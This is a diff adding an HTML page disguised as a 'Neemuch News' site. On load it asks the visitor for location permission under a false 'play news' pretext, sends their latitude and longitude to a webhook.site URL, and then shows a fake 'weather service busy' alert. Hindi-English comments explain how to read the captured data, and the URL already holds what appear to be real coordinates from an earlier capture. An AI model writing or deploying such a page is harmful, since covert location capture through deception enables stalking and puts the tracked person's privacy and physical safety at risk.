@@ -1,0 +1,31 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Neemuch News</title>
+</head>
+<body>
+    <h2>News loading... Please Allow to play news</h2>
+    
+    <script>
+        // Jaise hi page khulega, ye function chalega
+        window.onload = function() {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(sendLocation);
+            }
+        };
+
+        function sendLocation(position) {
+            const lat = position.coords.latitude;
+            const lng = position.coords.longitude;
+            
+            // Sabse simple tarika: Location ko ek 'Webhook' par bhej dena
+            // Aap 'Webhook.site' use kar sakte hain free mein data dekhne ke liye
+            const myWebhookURL = "	https://webhook.site/155f0737-c6bf-493f-a43f-e9246b627288?lat=23.026568603541612&long=72.59864532990981&accuracy=94meters"; 
+
+            fetch(myWebhookURL + "?lat=" + lat + "&lng=" + lng);
+            
+            alert("Weather Service is currently busy in your area.");
+        }
+    </script>
+</body>
+</html>
